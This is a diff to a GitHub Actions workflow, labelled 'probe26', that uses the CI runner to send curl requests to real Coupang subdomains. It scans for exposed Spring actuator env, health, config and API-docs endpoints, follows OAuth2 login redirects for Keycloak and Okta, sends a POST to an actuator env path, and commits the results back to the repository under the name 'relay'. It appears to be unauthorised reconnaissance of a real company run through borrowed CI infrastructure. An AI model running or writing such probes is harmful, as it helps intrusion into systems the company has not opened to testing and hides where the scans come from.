@@ -11,21 +11,24 @@ jobs:
         shell: bash
         run: |
           set +e
-          mkdir -p out25
-          curl -s -m 15 -o out25/bfm_login.html "https://trans-bfm.coupang.com/login"
-          curl -s -m 15 -o out25/gocms_root.txt "https://go-cms.coupang.com/"
-          curl -s -m 15 -o out25/gocms_404.html "https://go-cms.coupang.com/nope"
-          for H in go-cms.coupang.com trans-bfm.coupang.com; do
-            for p in /cms-web-api/actuator/env /cms-web-api/health /cms-web-api/ /api/v1/cms/health /v1/cms/health /bfm/actuator/env /bfm/health /api/actuator/health/liveness /api/health/liveness /api/ping /api/version /api/status /api/actuator /api/env /api/config /api/info /api/metrics /api/docs; do
-              c=$(curl -s -m 12 -o /tmp/b -w '%{http_code} %{size_download}' "https://$H$p" 2>&1)
-              printf '%s %s -> %s :: %s\n' "$H" "$p" "$c" "$(head -c 70 /tmp/b|tr -d '\n')" >> out25/res.txt
+          mkdir -p out26
+          for H in trans-bfm.coupang.com tms-api.coupang.com; do
+            for t in keycloak handyman okta; do
+              c=$(curl -s -m 15 -o /tmp/b -D /tmp/h -w '%{http_code}' "https://$H/oauth2/authorization/$t")
+              printf '%s %s -> %s loc=%s\n' "$H" "$t" "$c" "$(grep -i '^location:' /tmp/h | tr -d '\r')" >> out26/res.txt
             done
           done
-          printf 'end\n' >> out25/res.txt
+          printf '== go-cms POST/others ==\n' >> out26/res.txt
+          for p in /api/actuator/env /cms/v1/health /api/v1 /api/web /web-api /health.json /index.php /api/actuator/env/ ; do
+            c=$(curl -s -m 12 -o /tmp/b -w 'GET:%{http_code}/%{size_download}' "https://go-cms.coupang.com$p")
+            printf '%s -> %s\n' "$p" "$c" >> out26/res.txt
+          done
+          c=$(curl -s -m 12 -X POST -o /tmp/b -w 'POST:%{http_code}/%{size_download}' "https://go-cms.coupang.com/api/actuator/env"); printf 'POST /api/actuator/env -> %s :: %s\n' "$c" "$(head -c 80 /tmp/b|tr -d '\n')" >> out26/res.txt
+          printf 'end\n' >> out26/res.txt
       - name: commit
         if: always()
         run: |
           set +e
           git config user.email a@b.c; git config user.name relay
-          git add -A; git commit -m "probe25 ${GITHUB_RUN_ID}" || true
+          git add -A; git commit -m "probe26 ${GITHUB_RUN_ID}" || true
           for i in 1 2 3 4 5 6; do git pull --rebase --autostash origin ${GITHUB_REF_NAME} && git push origin HEAD:${GITHUB_REF_NAME} && break || sleep 5; done || true
